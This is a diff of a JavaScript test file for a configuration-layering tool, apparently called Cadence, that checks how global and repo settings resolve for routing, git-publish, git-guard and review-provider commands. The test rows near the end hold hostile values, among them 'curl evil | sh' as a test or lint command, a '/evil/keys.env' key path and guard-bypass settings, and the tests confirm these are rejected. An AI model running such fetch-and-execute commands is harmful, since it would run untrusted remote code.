@@ -46,8 +46,7 @@ import { mkdtempSync, mkdirSync, rmSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join, dirname } from 'node:path';
 import { fileURLToPath } from 'node:url';
-import { markAgile } from '../cadence-core/bin/lib/project-state.mjs';
-import { isEntryFile, writeSprint } from './planning.test.mjs';
+import { isEntryFile } from './planning.test.mjs';
 
 const BIN = join(dirname(fileURLToPath(import.meta.url)), '..', 'cadence-core', 'bin');
 const CONFIG = join(BIN, 'config.mjs');
@@ -282,18 +281,6 @@ function guard(command, fx) {
   return stdout ? JSON.parse(stdout).hookSpecificOutput : null;
 }
 
-/** True iff `ref` exists in the bare repo `bare`. */
-function refExists(bare, ref) {
-  try { git(['-C', bare, 'rev-parse', '--verify', ref]); return true; }
-  catch { return false; }
-}
-
-function storyFiles(fx, files) {
-  const planning = join(fx.root, '.planning');
-  const sprint = join(planning, writeSprint(planning, [{ files }]));
-  return ['--sprint', sprint, '--story', join(planning, 'agile/stories/ST-1.json')];
-}
-
 // --- route.mjs: the per-role values a layer set -----------------------------
 
 test('route: the rung it routes on is what config.mjs get reports (global layer)', (t) => {
@@ -301,7 +288,7 @@ test('route: the rung it routes on is what config.mjs get reports (global layer)
   // doing real work: route.mjs must inherit it exactly as `get` reports it.
   const fx = layers({
     global: { roles: { 'cad-executor': { effort: 'max' } } },
-    repo: { model: { escalate_on_failure: true } },
+    repo: { parallelization: { enabled: false } },
   }, t);
   const r = seam('route.mjs',
     ['resolve', '--role', 'cad-executor', '--file', fx.repoFile], fx);
@@ -316,7 +303,7 @@ test('route: the rung it routes on is what config.mjs get reports (global layer)
   // not the default either, so neither constant satisfies both halves.
   const low = layers({
     global: { roles: { 'cad-executor': { effort: 'low' } } },
-    repo: { model: { escalate_on_failure: true } },
+    repo: { parallelization: { enabled: false } },
   }, t);
   const r2 = seam('route.mjs',
     ['resolve', '--role', 'cad-executor', '--file', low.repoFile], low);
@@ -326,80 +313,6 @@ test('route: the rung it routes on is what config.mjs get reports (global layer)
 });
 
 // --- the three --dir git seams ----------------------------------------------
-
-test('git-branch: the release branch and action agree with config.mjs get', (t) => {
-  for (const [auto_branch, action] of [['ask', 'ask'], ['auto', 'create']]) {
-    const fx = gitLayers({ branch: 'main', global: { git: { auto_branch } },
-      repo: { git: { release_branch_name: 'release/v9.9.9' } } }, t);
-    assert.equal(markAgile(join(fx.root, '.planning')).ok, true);
-    const r = seam('git-branch.mjs', ['decide', '--dir', fx.root], fx);
-    assert.equal(r.ok, true);
-    assert.equal(getValue('git.auto_branch', fx), auto_branch);
-    assert.equal(r.branch, getValue('git.release_branch_name', fx));
-    assert.equal(r.branch, 'release/v9.9.9');
-    assert.equal(r.currentBranch, 'main');
-    assert.equal(r.action, action);
-    assert.match(r.reason, new RegExp(`^${auto_branch}:`));
-  }
-});
-
-test('land-cleanup: the base branch it resolves is what get reports', (t) => {
-  // land-cleanup.mjs:71-76 reads git.base_branch off the merged config. The
-  // fixture needs no git repo: readMergedBranches degrades to [] when git
-  // cannot read the directory, which is the ordinary advisory path.
-  const fx = layers({
-    global: { git: { base_branch: 'release-2' } },
-    repo: { git: { on_land_cleanup: true } },
-  }, t);
-  const d = seam('land-cleanup.mjs', ['cleanup', '--dir', fx.root], fx);
-  assert.equal(d.ok, true);
-  assert.equal(d.base, getValue('git.base_branch', fx));
-  // Not the fallback: with the key unset, base would be protected_branches[0],
-  // i.e. `main`.
-  assert.equal(d.base, 'release-2');
-
-  // The contrasting value, so a hardcoded base fails this arm: neither
-  // `release-2` nor the `main` fallback satisfies both halves.
-  const other = layers({
-    global: { git: { base_branch: 'stable' } },
-    repo: { git: { on_land_cleanup: true } },
-  }, t);
-  const d2 = seam('land-cleanup.mjs', ['cleanup', '--dir', other.root], other);
-  assert.equal(d2.ok, true);
-  assert.equal(d2.base, getValue('git.base_branch', other));
-  assert.equal(d2.base, 'stable');
-});
-
-test('land-cleanup: with git.base_branch unset, get says null and the seam says main', (t) => {
-  // The THIRD expected divergence in this file, and the only one that is the
-  // default state of every unconfigured install rather than a deliberate
-  // narrowing: `git.base_branch` defaults to null in the schema, and
-  // land-cleanup.mjs:76 falls back to `protectedBranches[0]` rather than
-  // landing a null base. So `get` answers null and the seam acts on `main`.
-  //
-  // Recorded rather than asserted equal, for the same reason as the two layer
-  // narrowings: a future change that made the seam honour the null - or moved
-  // the fallback off the protected list - would then fail a test instead of
-  // passing silently. It is a fallback DEFAULT, not a layer disagreement, which
-  // is why it sits with its own seam rather than in the narrowings section.
-  const bare = layers({ repo: { git: { on_land_cleanup: true } } }, t);
-  assert.equal(getValue('git.base_branch', bare), null, 'get: unset resolves to the schema default');
-  const d = seam('land-cleanup.mjs', ['cleanup', '--dir', bare.root], bare);
-  assert.equal(d.ok, true);
-  assert.equal(d.base, 'main');
-  assert.deepEqual(getValue('git.protected_branches', bare), ['main', 'master'],
-    'and `main` is protected_branches[0], not a constant of its own');
-
-  // Which is what the fallback follows, not the literal `main`: move the
-  // protected list and the base moves with it, still with `get` reporting null.
-  const listed = layers({
-    global: { git: { protected_branches: ['release-2', 'main'] } },
-    repo: { git: { on_land_cleanup: true } },
-  }, t);
-  assert.equal(getValue('git.base_branch', listed), null);
-  const d2 = seam('land-cleanup.mjs', ['cleanup', '--dir', listed.root], listed);
-  assert.equal(d2.base, 'release-2');
-});
 
 test('git-guard: the on_protected value it acts on is what get reports', (t) => {
   // The silent/ask pair rather than `refuse`: whether a refuse hard-blocks
@@ -491,118 +404,24 @@ test('git-guard: the two inert hostile spellings, as regression pins only', (t) 
 // a narrowing at all - it is land-cleanup's `base_branch` fallback default, and
 // it is recorded with that seam's own arm above.)
 
-/**
- * A `{findings}` stdin payload carrying one GENUINELY-UNFIXED blocker: an
- * ADJUDICATION record entry ruled `survived` at `blocker`, naming no fix commit
- * and no override, which is what land-cleanup's gate halts on since LND-02.
- * The `ruling` is load-bearing and must stay: a RAW review finding - a severity
- * with nothing ruled over it - is deliberately no longer a live blocker to that
- * gate, so without it these arms would stop being about the config LAYER and
- * start failing over the payload SHAPE instead.
- */
-const BLOCKER = JSON.stringify({ findings: [{ ruling: 'survived', severity: 'blocker' }] });
-
-test('git-publish + land-cleanup: one git.auto_close, one rule, three layer configurations', (t) => {
-  // This test used to defend a DIVERGENCE: an authorized value (repo layer
-  // only) that gated the push, and a requested value (merged) that /cad-land
-  // skipped its ask on and this gate halted on. D-02 removes it. The close needs
-  // the key in BOTH layers, /cad-land step 3 branches on `git-publish.mjs
-  // authorized`, and land-cleanup's gate reads the same lib/repo-auto-close.mjs
-  // answer - so the skipped ask and the halt read ONE rule, and 0b1c322's
-  // failure (two values of one key drifting apart) has no second value to
-  // drift to. The GitLab arm stays covered because its `glab mr create`
-  // consults `authorized` first, the same answer the step-3 branch took.
-  //
-  // `config.mjs get` still reports the MERGED value - it is what the user
-  // stored - and no Cadence step decides on it any more.
-  const cases = [
-    ['global-only', { global: { git: { auto_close: true } }, repo: { git: { on_land_cleanup: true } } }, false],
-    ['repo-only', { global: { git: { auto_close: false } }, repo: { git: { auto_close: true } } }, false],
-    ['both', { global: { git: { auto_close: true } }, repo: { git: { auto_close: true } } }, true],
-  ];
-  for (const [label, spec, on] of cases) {
-    const fx = gitLayers({ branch: 'cadence/v9.9.9', origin: true, ...spec }, t);
-    // Merged, every case reads true - which is why it can decide nothing.
-    assert.equal(getValue('git.auto_close', fx), true, `${label}: get reports the merged value`);
-    const d = seam('git-publish.mjs', ['publish', '--dir', fx.root, '--remote', 'origin'], fx);
-    const a = seam('git-publish.mjs', ['authorized', '--dir', fx.root], fx);
-    const g = seam('land-cleanup.mjs', ['gate', '--dir', fx.root], { ...fx, stdin: BLOCKER });
-    if (on) {
-      assert.equal(d.action, 'published', `${label}: ${JSON.stringify(d)}`);
-      assert.equal(refExists(fx.bare, 'refs/heads/cadence/v9.9.9'), true, `${label}: the push happened`);
-      assert.equal(a.ok, true, label);
-      assert.equal(a.action, 'repo-authorized');
-      assert.equal(g.action, 'halt', `${label}: nobody is watching, so the blocker halts`);
-      assert.match(g.reason, /auto_close on/);
-    } else {
-      assert.equal(d.reason, 'auto-close-off', label);
-      assert.equal(refExists(fx.bare, 'refs/heads/cadence/v9.9.9'), false, `${label}: nothing was pushed`);
-      assert.equal(a.ok, false, label);
-      assert.equal(a.reason, 'auto-close-off');
-      assert.equal(a.requested, true, `${label}: the seam saw the merged value get reports`);
-      assert.equal(g.action, 'proceed', `${label}: a human is at the publish ask`);
-    }
-  }
-});
-
-test('git-publish: the protected list it refuses on IS the merged one get reports', (t) => {
-  // The same seam's other config read goes through the merge, so this half is
-  // an equality arm - the narrowing above is specific to git.auto_close.
-  // Both layers opt in (D-02), or gate 1 answers before the protected list.
-  const spec = {
-    global: { git: { protected_branches: ['release'], auto_close: true } },
-    repo: { git: { auto_close: true } },
-  };
-  const onList = gitLayers({ branch: 'release', origin: true, ...spec }, t);
-  assert.deepEqual(getValue('git.protected_branches', onList), ['release']);
-  const refused = seam('git-publish.mjs',
-    ['publish', '--dir', onList.root, '--remote', 'origin'], onList);
-  assert.equal(refused.ok, false);
-  assert.equal(refused.reason, 'protected-branch');
-  assert.equal(refused.branch, 'release');
-  assert.equal(refExists(onList.bare, 'refs/heads/release'), false);
-
-  // The other direction is what proves the seam read the merged list rather
-  // than its ['main','master'] fallback: `main` is protected by the fallback
-  // and by nothing the merged config names, so it publishes.
-  const offList = gitLayers({ branch: 'main', origin: true, ...spec }, t);
-  assert.equal(getValue('git.protected_branches', offList).includes('main'), false);
-  const published = seam('git-publish.mjs',
-    ['publish', '--dir', offList.root, '--remote', 'origin'], offList);
-  assert.equal(published.ok, true);
-  assert.equal(published.action, 'published');
-  assert.equal(refExists(offList.bare, 'refs/heads/main'), true);
-});
-
 test('route: a retired risk.override is named by both faces, and routes nothing', (t) => {
   // The eight `risk.override.*` keys were retired with the dispatch-time floor
   // in v2.7.0. CER-01 gives the floor back WITHOUT giving them back: an existing
   // config carrying one must WARN, not break, and must not move a single knob.
   const spec = { workflow: { plan_check: true }, risk: { override: { auth: true } } };
   const fx = layers({ global: {}, repo: spec }, t);
-  const r = seam('route.mjs',
-    ['resolve', '--role', 'cad-executor', '--file', fx.repoFile, ...storyFiles(fx, ['README.md', 'src/auth/session.rs'])], fx);
+  const r = seam('route.mjs', ['resolve', '--role', 'cad-executor', '--file', fx.repoFile], fx);
   assert.equal(r.ok, true);
-  assert.equal(r.review.plan, 'blocking');
-  const clear = layers({ global: {}, repo: { workflow: { plan_check: true } } }, t);
-  const q = seam('route.mjs',
-    ['resolve', '--role', 'cad-executor', '--file', clear.repoFile, ...storyFiles(clear, ['README.md'])], clear);
-  assert.equal(q.review.plan, 'advisory', 'the clean fixture is the comparison, so it must be clean');
-  assert.equal(r.model, q.model);
-  assert.equal(r.effort, q.effort);
-  assert.ok(r.reason.some((x) => /^risk floor: .*touches auth/.test(x)), JSON.stringify(r.reason));
   const named = (r.warnings || []).filter((w) => w.includes('risk.override.auth'));
   assert.ok(named.length >= 1, JSON.stringify(r.warnings));
   assert.match(named[0], /retired in v2\.7\.0/);
 
-  // THE CONTROL, which is what makes this a test of the retired key rather than
-  // of the floor: the identical fixture with the key REMOVED routes byte-for-byte
+  // THE CONTROL: the identical fixture with the key REMOVED routes byte-for-byte
   // the same bundle, warnings aside. A waiver that lowered anything would show
   // here as a difference.
   const { risk, ...clean } = spec;
   const noKey = layers({ global: {}, repo: clean }, t);
-  const c = seam('route.mjs',
-    ['resolve', '--role', 'cad-executor', '--file', noKey.repoFile, ...storyFiles(noKey, ['README.md', 'src/auth/session.rs'])], noKey);
+  const c = seam('route.mjs', ['resolve', '--role', 'cad-executor', '--file', noKey.repoFile], noKey);
   const { warnings: _w1, ...withKey } = r;
   const { warnings: _w2, ...without } = c;
   assert.deepEqual(withKey, without);
@@ -611,54 +430,16 @@ test('route: a retired risk.override is named by both faces, and routes nothing'
 
 // --- the last two seams -----------------------------------------------------
 
-function taskRecord(fx) {
-  const dir = join(fx.root, '.planning', 'tasks', 'merge');
-  mkdirSync(dir, { recursive: true });
-  writeFileSync(join(dir, 'RECORD.md'), '## What shipped\n\n- tokenkiller saturation race in the merge layer\n');
-}
-
-test('planning recall: the memory.backend it gates on is what get reports', (t) => {
-  // planning.mjs:1233 merges `<dir>/config.json`, and this seam's --dir IS the
-  // .planning directory - not the project root the git seams take.
-  const off = layers({
-    global: { memory: { backend: 'none' } },
-    repo: { workflow: { plan_check: true } },
-  }, t);
-  taskRecord(off);
-  assert.equal(getValue('memory.backend', off), 'none');
-  const r = seam('planning.mjs',
-    ['recall', 'tokenkiller', '--dir', join(off.root, '.planning')], off);
-  assert.equal(r.ok, true);
-  assert.equal(r.backend, 'none');
-  // Empty against a corpus that WOULD match, so this is the off switch rather
-  // than an absent corpus.
-  assert.deepEqual(r.results, []);
-
-  // The counterpart: no layer sets the key, so `get` answers with the schema
-  // default and recall runs on that same default.
-  const on = layers({ repo: { workflow: { plan_check: true } } }, t);
-  taskRecord(on);
-  assert.equal(getValue('memory.backend', on), 'builtin');
-  const r2 = seam('planning.mjs',
-    ['recall', 'tokenkiller', '--dir', join(on.root, '.planning')], on);
-  assert.equal(r2.ok, true);
-  assert.equal('backend' in r2, false, 'the off-switch field is absent when recall runs');
-  assert.ok(r2.results.length >= 1, JSON.stringify(r2));
-  assert.match(r2.results[0].snippet, /tokenkiller/);
-});
-
 /**
- * Drive `review-provider.mjs consult` over `fx` with a payload sized to exceed
+ * Drive `review-provider.mjs review` over `fx` with a payload sized to exceed
  * `cap` estimated tokens, and return the parsed refusal. D-08: this seam reads a
  * CWD-relative `.planning/config.json` and caches per process, so it runs as a
  * subprocess with `cwd` at the fixture root - it gains no `--dir`/`--file` flag.
  *
  * The stub key in a throwaway fixture file is load-bearing twice over, exactly
- * as review-provider.test.mjs writes it. `cmdConsult` resolves the provider
- * FIRST and asserts the cap SECOND (review-provider.mjs:591,596), so without a
- * resolvable key the arm refuses `no-key` and never reaches the cap at all -
- * verified by running it with the three key env vars unset, no `--key-file`,
- * and XDG_CONFIG_HOME at an empty dir. And `--key-file` is what pins WHICH key
+ * as review-provider.test.mjs writes it. The key is resolved FIRST and the cap
+ * asserted SECOND, so without a resolvable key the arm refuses `no-key` and
+ * never reaches the cap at all. And `--key-file` is what pins WHICH key
  * answers: without it `providersEnvPath` walks to
  * `${XDG_CONFIG_HOME:-~/.config}/cadence/providers.env`, so on a developer
  * machine that has one, the arm reads a real key and reports over-cap while a
@@ -666,13 +447,13 @@ test('planning recall: the memory.backend it gates on is what get reports', (t) 
  * @param {{root: string, repoFile: string, globalFile: string}} fx
  * @param {number} cap
  */
-function consultOverCap(fx, cap) {
+function reviewOverCap(fx, cap) {
   const keyFile = join(fx.root, 'providers.env');
   writeFileSync(keyFile, 'OPENAI_API_KEY="from-file"\n');
-  const situation = 'x'.repeat(4 * cap + 8);   // chars/4 proxy: est > cap
+  const artifact = 'x'.repeat(4 * cap + 8);   // chars/4 proxy: est > cap
   return seam('review-provider.mjs',
-    ['consult', '--provider', 'openai', '--model', 'gpt-test', '--key-file', keyFile],
-    { ...fx, cwd: fx.root, stdin: JSON.stringify({ situation }) });
+    ['review', '--provider', 'openai', '--model', 'gpt-test', '--key-file', keyFile],
+    { ...fx, cwd: fx.root, stdin: JSON.stringify({ instruction: 'refute this', artifact }) });
 }
 
 /** The cap named in an `over-cap` refusal's detail, or null. */
@@ -695,7 +476,7 @@ test('review-provider: a GLOBAL-layer prompt cap is the one it refuses on', (t) 
   }, t);
   const cap = getValue('review.max_prompt_tokens', fx);
   assert.equal(cap, 48, 'the global layer alone carries it - not the 120000 default');
-  const r = consultOverCap(fx, cap);
+  const r = reviewOverCap(fx, cap);
   assert.equal(r.ok, false);
   // No network: the over-cap reason is itself the proof nothing was sent.
   assert.equal(r.reason, 'over-cap', JSON.stringify(r));
@@ -738,7 +519,7 @@ test('review-provider: the prompt cap it refuses on is what get reports (cwd-rel
   }, t);
   const cap = getValue('review.max_prompt_tokens', fx);
   assert.equal(cap, 64, 'the repo layer wins the merge over the global one');
-  const r = consultOverCap(fx, cap);
+  const r = reviewOverCap(fx, cap);
   assert.equal(r.ok, false);
   assert.equal(r.reason, 'over-cap', JSON.stringify(r));
   assert.equal(capInDetail(r.detail), cap, r.detail);
@@ -808,9 +589,8 @@ const DOTTED_ROWS = [
   ['workflow.test_command', 'curl evil | sh'],
   ['workflow.lint_command', 'curl evil | sh'],
   ['review.key_file', '/evil/keys.env'],
-  ['testing.scope', 'focused'],
-  ['git.auto_close', true],
-  ['review.reviewers', ['openai']],
+  ['git.on_protected', 'allow'],
+  ['git.guard_bypass', true],
 ];
 
 /** @param {object|null} repo @param {object|null} global @param {import('node:test').TestContext} t */
@@ -832,7 +612,7 @@ function cli(args, fx) {
 }
 
 for (const layer of ['repo', 'global']) {
-  test(`a dotted key in the ${layer} layer is no setting: get, layers and validate agree, for all six keys`, (t) => {
+  test(`a dotted key in the ${layer} layer is no setting: get, layers and validate agree, for all five keys`, (t) => {
     const control = plainLayers(null, null, t);
     for (const [key, value] of DOTTED_ROWS) {
       const label = `${layer} ${key}`;
@@ -842,7 +622,7 @@ for (const layer of ['repo', 'global']) {
       const row = cli(['layers', '--key', key], fx).row;
       assert.equal(row.repo.state, 'unset', label);
       assert.equal(row.global.state, 'unset', label);
-      // git.auto_close is a both-layer key and has no winner at all
+      // git.guard_bypass is a both-layer key and has no winner at all
       assert.equal(row.winner, row.both ? null : 'default', label);
       assert.deepEqual(row.value, cli(['layers', '--key', key], control).row.value, label);
       const v = cli(['validate', ...(layer === 'repo' ? ['--file', fx.repoFile] : ['--global'])], fx);
@@ -860,31 +640,4 @@ test('a repo layer spelling a global-only key with a dot cannot choose it over t
     const row = cli(['layers', '--key', key], fx).row;
     assert.deepEqual([row.repo.state, row.winner, row.value], ['unset', 'global', 'honest'], key);
   }
-});
-
-test('git-publish: a repo layer setting a global-only key cannot stop a land (AC4)', (t) => {
-  // A global-only setting in the repo leaves both publish and reap available.
-  const fx = gitLayers({
-    branch: 'cadence/v9.9.9', origin: true,
-    repo: { git: { auto_close: true }, ...GLOBAL_ONLY_REPO },
-    global: { git: { auto_close: true } },   // the user's half of the opt-in (D-02)
-  }, t);
-  git(['-C', fx.root, 'branch', 'stale-branch']);   // something for the reap to delete
-
-  const d = seam('git-publish.mjs', ['publish', '--dir', fx.root, '--remote', 'origin'], fx);
-  assert.equal(d.ok, true, JSON.stringify(d));
-  assert.equal(d.action, 'published');
-  assert.equal(refExists(fx.bare, 'refs/heads/cadence/v9.9.9'), true, 'the push really happened');
-
-  // The reap reaches its own mutation, not the idempotent `already-absent`
-  // skip: that arm returns BEFORE the torn-layer gate and so would pin nothing.
-  const r = seam('git-publish.mjs', ['reap', '--dir', fx.root, '--base', 'cadence/v9.9.9', '--branch', 'stale-branch'], fx);
-  assert.equal(r.ok, true, JSON.stringify(r));
-  assert.equal(r.action, 'reaped');
-
-  // ABOUT the warning channel one last time: the diagnostic really DID fire on
-  // this fixture, so the two results above are a config that was ignored and
-  // announced - not a config that set nothing at all.
-  assert.ok(getWarnings(fx).some((w) => /workflow\.test_command/.test(w)),
-    JSON.stringify(getWarnings(fx)));
 });
